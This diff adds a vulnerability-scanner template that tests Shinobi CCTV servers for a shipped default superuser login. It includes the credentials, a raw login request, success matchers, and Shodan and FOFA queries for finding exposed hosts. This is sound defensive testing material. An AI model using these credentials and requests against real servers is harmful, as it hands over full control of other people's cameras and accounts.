@@ -1,0 +1,48 @@
+id: shinobi-default-login
+
+info:
+  name: Shinobi - Default Login
+  author: s4e-io
+  severity: high
+  description: |
+    Shinobi contains a default login caused by the superuser account admin@shinobi.video with the password admin shipped in super.json, letting remote attackers log in to the superuser panel and manage every account, camera and system setting of the CCTV server.
+  reference:
+    - https://gitlab.com/Shinobi-Systems/Shinobi/-/blob/e6cdbfe42a1ece81683deaf2ac9d6f2131c6466e/super.sample.json
+    - https://gitlab.com/Shinobi-Systems/Shinobi/-/blob/e6cdbfe42a1ece81683deaf2ac9d6f2131c6466e/libs/auth/utils.js
+    - https://docs.shinobi.video/system/superuser
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+    cvss-score: 8.3
+    cwe-id: CWE-522
+  metadata:
+    verified: true
+    max-request: 1
+    vendor: shinobi
+    product: shinobi
+    shodan-query: http.html:"Powered by Shinobi"
+    fofa-query: body="Powered by Shinobi"
+  tags: shinobi,default-login
+
+variables:
+  username: "admin@shinobi.video"
+  password: "admin"
+
+http:
+  - raw:
+      - |
+        POST /super HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+
+        mail={{url_encode(username)}}&pass={{password}}&function=super
+
+    host-redirects: true
+    max-redirects: 2
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'contains_all(body, "$user=", "\"sessionKey\"", "Shinobi")'
+          - 'contains(content_type, "text/html")'
+          - 'status_code == 200'
+        condition: and
